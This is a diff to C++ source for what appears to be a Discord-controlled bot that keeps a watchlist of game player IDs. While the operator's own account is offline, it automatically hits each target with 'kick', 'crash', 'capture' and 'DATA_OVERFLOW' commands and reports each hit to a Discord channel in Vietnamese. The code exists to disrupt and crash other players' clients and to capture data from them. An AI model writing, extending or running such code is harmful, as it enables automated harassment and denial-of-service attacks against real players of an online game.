@@ -1266,6 +1266,16 @@ json cpQueryFriendInfo(int64_t targetUin, int64_t selfUin = 0) {
     return (code == 0 && info.is_object()) ? info : json();
 }
 
+json cpBatchFriendInfo(const std::vector<int64_t>& uins, int64_t selfUin = 0) {
+    json clean = json::array();
+    for (int64_t u : uins) {
+        if (u > 1000) clean.push_back(u);
+    }
+    if (clean.empty()) return json::object();
+    auto [code, info] = cpRpc("batch_friend_info", json::array({clean}), selfUin, false, 4.0);
+    return (code == 0 && info.is_object()) ? info : json::object();
+}
+
 json parseLuaStatusinfo(const json& statusinfo) {
     json res = {{"state", "offline"}, {"room_id", ""}, {"room_password", ""}, {"room_name", ""}, {"map_id", ""}, {"cur_p", nullptr}, {"max_p", nullptr}};
     if (!statusinfo.is_array() || statusinfo.empty()) return res;
@@ -2189,45 +2199,173 @@ bool acchmRenameWs(int64_t uin, const std::string& token, const std::string& dev
 struct WatchEntry {
     int64_t uin = 0;
     std::string chId;
-    std::string lastState;
+    std::string nick;
+    bool autoKick = true;
+    double autoKickUntil = 0.0;
+    bool autoKickTips = false;
+    std::string autoKickTipsText;
+    int autoKickTipsCount = 3;
     double lastKickTs = 0.0;
 };
 std::mutex gWatchMtx;
 std::map<int64_t, WatchEntry> gWatchMap;
+std::atomic<bool> gWatchStandby{true};
+
+bool isFriendOnlineOrInRoom(const json& fi, std::string* outRid = nullptr) {
+    if (!fi.is_object() || fi.empty()) return false;
+    bool online = fi.contains("online")
+               && ((fi["online"].is_boolean() && fi["online"].get<bool>())
+                   || (fi["online"].is_number_integer() && fi["online"].get<int64_t>() != 0));
+    json rs = parseLuaStatusinfo(fi.contains("statusinfo") ? fi["statusinfo"] : json());
+    std::string rid = jstr(rs, "room_id");
+    if (rid.empty() && fi.contains("roomstatus") && fi["roomstatus"].is_object()) {
+        rid = jstr(fi["roomstatus"], "roomid");
+    }
+    if (outRid) *outRid = rid;
+    return online || !rid.empty();
+}
+
+void loadWatchEntries() {
+    json data = json::object();
+    std::string envJson = trim(envStr("MW_WATCH_JSON"));
+    if (!envJson.empty()) {
+        try { data = json::parse(envJson); } catch (...) {}
+    }
+    if (!data.is_object() || data.empty()) {
+        std::string wf = envStr("MW_WATCH_FILE", "mw_watch_cloud.json");
+        std::ifstream ifs(wf);
+        if (!ifs.is_open()) ifs.open("../mw_watch.json");
+        if (ifs.is_open()) {
+            try { ifs >> data; } catch (...) {}
+        }
+    }
+    if (!data.is_object()) return;
+
+    std::lock_guard<std::mutex> lk(gWatchMtx);
+    gWatchMap.clear();
+    double now = nowSec();
+    for (auto it = data.begin(); it != data.end(); ++it) {
+        if (!it.value().is_object()) continue;
+        const json& v = it.value();
+        if (!v.value("auto_kick", false)) continue;
+        int64_t uin = jint(v, "uin", isAllDigits(it.key()) ? std::stoll(it.key()) : 0LL);
+        if (uin <= 1000 || isOwnedUin(std::to_string(uin))) continue;
+        double untilTs = v.contains("auto_kick_until") && v["auto_kick_until"].is_number()
+            ? v["auto_kick_until"].get<double>() : 0.0;
+        if (untilTs > 0.0 && now >= untilTs) continue;
+
+        WatchEntry e;
+        e.uin = uin;
+        e.chId = jstr(v, "channel_id");
+        e.nick = jstr(v, "last_nick");
+        e.autoKick = true;
+        e.autoKickUntil = untilTs;
+        e.autoKickTips = v.value("auto_kick_tips", false);
+        e.autoKickTipsText = trim(jstr(v, "auto_kick_tips_text"));
+        e.autoKickTipsCount = std::max(0, std::min((int)jint(v, "auto_kick_tips_count", 3), 10));
+        gWatchMap[uin] = std::move(e);
+    }
+    std::printf("%s [watch] Loaded %zu active Auto-Kick target(s) (active only when main UIN %s is offline)\n",
+                timeStr().c_str(), gWatchMap.size(), gMainUinStr.c_str());
+    std::fflush(stdout);
+}
 
 void runWatchLoop(const std::string& token, std::atomic<bool>& stopFlag) {
+    bool announcedState = false;
     while (!stopFlag.load()) {
-        sleepMs(5000);
+        sleepMs(6000);
         if (stopFlag.load()) break;
-        std::vector<WatchEntry> list;
+
+        int64_t mainUin = CONFIG::DEFAULT_MAIN_UIN;
+        {
+            std::lock_guard<std::mutex> lk(gAuthMtx);
+            if (isAllDigits(gMainUinStr)) mainUin = std::stoll(gMainUinStr);
+        }
+
+        // Only fire GitHub Auto-Kick when main UIN is offline / not hanging the game.
+        json mainFi = cpQueryFriendInfo(mainUin);
+        if (!mainFi.is_object() || mainFi.empty()) {
+            if (gWatchStandby.load()) continue;
+        } else {
+            bool mainOnline = isFriendOnlineOrInRoom(mainFi);
+            bool prevStandby = gWatchStandby.exchange(mainOnline);
+            if (!announcedState || mainOnline != prevStandby) {
+                announcedState = true;
+                size_t cnt = 0;
+                { std::lock_guard<std::mutex> lk(gWatchMtx); cnt = gWatchMap.size(); }
+                std::printf("%s [watch] Main UIN %lld is %s -> GitHub Auto-Kick %s (%zu target(s))\n",
+                            timeStr().c_str(), (long long)mainUin,
+                            mainOnline ? "ONLINE" : "OFFLINE",
+                            mainOnline ? "STANDBY (PC active)" : "ACTIVE",
+                            cnt);
+                std::fflush(stdout);
+            }
+            if (mainOnline) continue;
+        }
+
+        double now = nowSec();
+        std::vector<WatchEntry> activeList;
         {
             std::lock_guard<std::mutex> lk(gWatchMtx);
-            for (const auto& [_, w] : gWatchMap) list.push_back(w);
-        }
-        if (list.empty()) continue;
-        double now = nowSec();
-        for (const auto& w : list) {
-            if (stopFlag.load()) break;
-            json fi = cpQueryFriendInfo(w.uin);
-            if (!fi.is_object() || fi.empty()) continue;
-            bool online = fi.contains("online") && ((fi["online"].is_boolean() && fi["online"].get<bool>()) || (fi["online"].is_number_integer() && fi["online"].get<int64_t>() != 0));
-            json rs = parseLuaStatusinfo(fi.contains("statusinfo") ? fi["statusinfo"] : json());
-            std::string rid = jstr(rs, "room_id");
-            if (rid.empty() && fi.contains("roomstatus") && fi["roomstatus"].is_object()) {
-                rid = jstr(fi["roomstatus"], "roomid");
+            for (auto& [u, w] : gWatchMap) {
+                if (!w.autoKick) continue;
+                if (w.autoKickUntil > 0.0 && now >= w.autoKickUntil) {
+                    w.autoKick = false;
+                    continue;
+                }
+                activeList.push_back(w);
             }
-            if ((online || !rid.empty()) && (now - w.lastKickTs >= 12.0)) {
-                auto [kOk, _m1] = cpSendDirect(w.uin, "kick");
-                auto [cOk, _m2] = cpSendDirect(w.uin, "capture", "", 2);
-                {
-                    std::lock_guard<std::mutex> lk(gWatchMtx);
-                    if (gWatchMap.count(w.uin)) gWatchMap[w.uin].lastKickTs = now;
+        }
+        if (activeList.empty()) continue;
+
+        std::map<int64_t, json> batchMap;
+        for (size_t off = 0; off < activeList.size() && !stopFlag.load(); off += 40) {
+            std::vector<int64_t> chunk;
+            for (size_t i = off; i < std::min(activeList.size(), off + 40); ++i) {
+                chunk.push_back(activeList[i].uin);
+            }
+            json b = cpBatchFriendInfo(chunk);
+            if (b.is_object()) {
+                for (auto bit = b.begin(); bit != b.end(); ++bit) {
+                    if (isAllDigits(bit.key()) && bit.value().is_object()) {
+                        batchMap[std::stoll(bit.key())] = bit.value();
+                    }
                 }
-                if (!w.chId.empty() && !token.empty()) {
-                    discordReply(token, w.chId, "", "[Watch GitHub] Phat hien UID `" + std::to_string(w.uin)
-                                 + "` online" + (rid.empty() ? "" : (" trong phong `" + rid + "`"))
-                                 + " -> da ban `kick+capture` (`" + ((kOk || cOk) ? "OK" : "ERR") + "`).");
-                }
+            }
+        }
+
+        for (const auto& w : activeList) {
+            if (stopFlag.load()) break;
+            auto it = batchMap.find(w.uin);
+            if (it == batchMap.end()) continue;
+            std::string rid;
+            if (!isFriendOnlineOrInRoom(it->second, &rid)) continue;
+            if (now - w.lastKickTs < 12.0) continue;
+
+            {
+                std::lock_guard<std::mutex> lk(gWatchMtx);
+                if (gWatchMap.count(w.uin)) gWatchMap[w.uin].lastKickTs = now;
+            }
+            if (w.autoKickTips && !w.autoKickTipsText.empty()) {
+                cpSendDirect(w.uin, "tips", w.autoKickTipsText);
+                if (w.autoKickTipsCount > 0) sleepMs(w.autoKickTipsCount * 1000);
+            }
+            bool kOk = kickCrashUin(w.uin, mainUin);
+            auto [cOk, _m2] = cpSendDirect(w.uin, "capture", "", 25);
+            bool ovOk = false;
+            if (!rid.empty()) {
+                auto [o, _m3] = cpSendDirect(w.uin, "overflow", "DATA_OVERFLOW", 60, 1024, "all");
+                ovOk = o;
+            }
+            std::printf("%s [watch] Auto-Kick %lld (PC offline) kick=%d cap=%d ov=%d\n",
+                        timeStr().c_str(), (long long)w.uin, kOk ? 1 : 0, cOk ? 1 : 0, ovOk ? 1 : 0);
+            std::fflush(stdout);
+            if (!w.chId.empty() && !token.empty()) {
+                std::string label = w.nick.empty() ? ("`" + std::to_string(w.uin) + "`")
+                                                   : ("**" + w.nick + "** (`" + std::to_string(w.uin) + "`)");
+                discordReply(token, w.chId, "", "[Watch GitHub | PC Offline] Phat hien " + label
+                             + " online" + (rid.empty() ? "" : (" trong phong `" + rid + "`"))
+                             + " -> da ban combo Auto-Kick (`" + ((kOk || cOk || ovOk) ? "OK" : "ERR") + "`).");
             }
         }
     }
@@ -2348,9 +2486,13 @@ void handleDiscordCommand(const std::string& token, const json& msg) {
         int64_t uin = std::stoll(uStr);
         {
             std::lock_guard<std::mutex> lk(gWatchMtx);
-            gWatchMap[uin] = {uin, chId, "", 0.0};
+            auto& e = gWatchMap[uin];
+            e.uin = uin;
+            e.chId = chId;
+            e.autoKick = true;
+            e.autoKickUntil = 0.0;
         }
-        discordReply(token, chId, msgId, "[Watch GitHub] Dang theo doi & tu kick UID `" + uStr + "` 24/7.");
+        discordReply(token, chId, msgId, "[Watch GitHub] Dang theo doi & tu kick UID `" + uStr + "` (tu chay khi PC offline).");
         return;
     }
 
@@ -2367,11 +2509,20 @@ void handleDiscordCommand(const std::string& token, const json& msg) {
 
     if (cmd == "watchlist" || cmd == "dstd" || cmd == "dangtheodoi" || cmd == "watches") {
         std::string s;
+        size_t cnt = 0;
         {
             std::lock_guard<std::mutex> lk(gWatchMtx);
-            for (const auto& [u, _] : gWatchMap) s += (s.empty() ? "`" : ", `") + std::to_string(u) + "`";
+            for (const auto& [u, w] : gWatchMap) {
+                if (!w.autoKick) continue;
+                ++cnt;
+                if (cnt <= 40) s += (s.empty() ? "`" : ", `") + std::to_string(u) + "`";
+            }
         }
-        discordReply(token, chId, msgId, s.empty() ? "[Watch GitHub] Danh sach trong." : ("[Watch GitHub] Dang theo doi: " + s));
+        std::string modeTxt = gWatchStandby.load() ? "STANDBY (PC dang online)" : "ACTIVE (PC offline)";
+        std::string extra = (cnt > 40) ? (" ... (+" + std::to_string(cnt - 40) + " UID)") : "";
+        discordReply(token, chId, msgId, cnt == 0
+            ? ("[Watch GitHub | " + modeTxt + "] Danh sach trong.")
+            : ("[Watch GitHub | " + modeTxt + "] Dang theo doi `" + std::to_string(cnt) + "` UID: " + s + extra));
         return;
     }
 
@@ -2617,6 +2768,7 @@ int main(int argc, char* argv[]) {
     int httpPort = envInt("PORT", envInt("MW_HTTP_PORT", 0));
 
     loadPoolAccounts();
+    loadWatchEntries();
     auto mapList = resolvePresetMaps(presetKey);
 
     if (runCloseOnly) {
@@ -2638,9 +2790,11 @@ int main(int argc, char* argv[]) {
     }
     std::thread discordThread;
     std::thread watchThread;
-    if (!discordToken.empty() && !runOnce) {
-        discordThread = std::thread([discordToken, &stopFlag]() { runDiscordBotLoop(discordToken, stopFlag); });
+    if (!runOnce) {
         watchThread = std::thread([discordToken, &stopFlag]() { runWatchLoop(discordToken, stopFlag); });
+        if (!discordToken.empty()) {
+            discordThread = std::thread([discordToken, &stopFlag]() { runDiscordBotLoop(discordToken, stopFlag); });
+        }
     }
 
     double startTs = nowSec();
